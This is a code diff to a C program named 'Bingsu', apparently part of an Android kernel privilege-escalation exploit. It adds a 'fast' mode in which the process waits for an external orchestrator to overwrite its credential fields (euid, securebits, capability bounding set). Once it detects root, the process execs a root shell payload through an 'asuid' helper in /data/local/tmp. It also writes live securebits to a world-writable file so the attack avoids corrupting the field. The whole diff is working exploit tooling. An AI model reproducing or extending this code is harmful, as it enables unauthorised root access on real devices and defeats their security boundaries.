@@ -43,6 +43,11 @@
 #endif
 
 #define BINGSU_CODENAME "Bingsu"
+#define BINGSU_SECFILE "/data/local/tmp/bingsu_securebits"
+
+static int marker_announced;
+static int fast_warned;
+static int last_securebits = -1;
 
 static long perf_open(struct perf_event_attr *a, pid_t pid, int cpu,
 		      int group, unsigned long flags)
@@ -198,6 +203,45 @@ static int all_zero(void)
 	return 1;
 }
 
+/* Fast path: the orchestrator writes only euid (+20), securebits (+36) and
+ * the low word of cap_bset (+64).  Real/saved IDs stay at the shell UID;
+ * asuid 0 normalizes them after the privileged-root exec.  Releasing is
+ * safe only when all three writes are visible: euid 0, securebits 0, and a
+ * full bounding set.  The remaining IDs are deliberately not checked. */
+static int cap_bnd_full(void)
+{
+	FILE *f = fopen("/proc/self/status", "r");
+	char line[256];
+	unsigned long long v;
+	int full = 0;
+
+	if (!f)
+		return 0;
+	while (fgets(line, sizeof(line), f)) {
+		if (sscanf(line, "CapBnd: %llx", &v) == 1) {
+			full = (v == 0xffffffffULL);
+			break;
+		}
+	}
+	fclose(f);
+	return full;
+}
+
+static int fast_ready(void)
+{
+	int u[4], g[4];
+	long sb;
+
+	if (!read_ids(u, g))
+		return 0;
+	if (u[1] != 0)
+		return 0;
+	sb = prctl(PR_GET_SECUREBITS, 0, 0, 0, 0);
+	if (sb != 0)
+		return 0;
+	return cap_bnd_full();
+}
+
 static void print_caps(const char *tag)
 {
 	FILE *f = fopen("/proc/self/status", "r");
@@ -228,6 +272,28 @@ static void print_securebits(const char *tag)
 		printf("%s SECUREBITS=%d\n", tag, sb);
 }
 
+/* The orchestrator cannot see securebits in /proc/<pid>/status, and the
+ * once-per-2s log line is too stale to decide whether a subtract landed.
+ * Publish the live value on every change so the gate can stop before a
+ * second subtract underflows the field. */
+static void publish_securebits(void)
+{
+	int sb = prctl(PR_GET_SECUREBITS, 0, 0, 0, 0);
+	char buf[32];
+	int fd, n;
+
+	if (sb == last_securebits)
+		return;
+	fd = open(BINGSU_SECFILE, O_WRONLY | O_CREAT | O_TRUNC, 0666);
+	if (fd < 0)
+		return;
+	n = snprintf(buf, sizeof(buf), "%d\n", sb);
+	if (n > 0)
+		write(fd, buf, (size_t)n);
+	close(fd);
+	last_securebits = sb;
+}
+
 int main(int argc, char **argv)
 {
 	unsigned int id = 219;
@@ -236,6 +302,7 @@ int main(int argc, char **argv)
 	uint64_t ptr = 0, site = 0;
 	long rc;
 	int i, r;
+	int fast_mode = 0;
 
 	if (argc > 1)
 		id = (unsigned int)strtoul(argv[1], NULL, 0);
@@ -243,12 +310,16 @@ int main(int argc, char **argv)
 		marker = argv[2];
 	if (argc > 3)
 		payload = argv[3];
+	if (argc > 4)
+		fast_mode = !strcmp(argv[4], "fast");
 	setvbuf(stdout, NULL, _IONBF, 0);
-	printf("%s hold pid=%d uid=%d euid=%d id=%u marker=%s payload=%s\n",
+	printf("%s hold pid=%d uid=%d euid=%d id=%u marker=%s payload=%s mode=%s\n",
 	       BINGSU_CODENAME, (int)getpid(), (int)getuid(),
-	       (int)geteuid(), id, marker, payload ? payload : "(id)");
+	       (int)geteuid(), id, marker, payload ? payload : "(id)",
+	       fast_mode ? "fast" : "full");
 	print_securebits("START");
 	print_caps("START");
+	publish_securebits();
 	unlink(marker);
 	r = scan_one(id, &ptr, &site);
 	if (r != 1) {
@@ -262,12 +333,48 @@ int main(int argc, char **argv)
 
 	/* 36000 * 100ms = 3600s; print status every 2s. */
 	for (i = 0; i < 36000; i++) {
+		publish_securebits();
 		if (access(marker, F_OK) == 0) {
+			if (!marker_announced) {
+				printf("MARKER seen\n");
+				print_ids("PRE");
+				print_caps("PRE");
+				print_securebits("PRE");
+				marker_announced = 1;
+			}
+			if (fast_mode) {
+				if (!fast_ready()) {
+					if (!fast_warned) {
+						printf("BINGSU_FAST_PARTIAL waiting-for-euid-securebits-capbnd\n");
+						fast_warned = 1;
+					}
+					usleep(100000);
+					continue;
+				}
+				unlink(marker);
+				marker_announced = 0;
+				fast_warned = 0;
+				printf("BINGSU_ROOT_OK\n");
+				if (payload) {
+					/* Go straight through asuid: /system/bin/sh
+					 * drops euid to the real UID on startup, which
+					 * would lose the privileged-root exec. */
+					printf("EXEC asuid payload=%s\n", payload);
+					execl("/data/local/tmp/asuid", "asuid", "0",
+					      "/system/bin/sh", payload,
+					      (char *)NULL);
+					perror("execl asuid payload");
+				} else {
+					printf("EXEC asuid id\n");
+					execl("/data/local/tmp/asuid", "asuid", "0",
+					      "/system/bin/id", (char *)NULL);
+					perror("execl asuid id");
+				}
+				return 4;
+			}
 			unlink(marker);
-			printf("MARKER seen\n");
-			print_ids("PRE");
-			print_caps("PRE");
-			print_securebits("PRE");
+			marker_announced = 0;
+			fast_warned = 0;
 			if (!all_zero()) {
 				printf("BINGSU_ROOT_PARTIAL waiting-for-more-writes\n");
 				continue;
@@ -304,6 +411,9 @@ int main(int argc, char **argv)
 				perror("execl id");
 			}
 			return 4;
+		} else {
+			marker_announced = 0;
+			fast_warned = 0;
 		}
 		if ((i % 20) == 19) {
 			print_ids("WAIT");
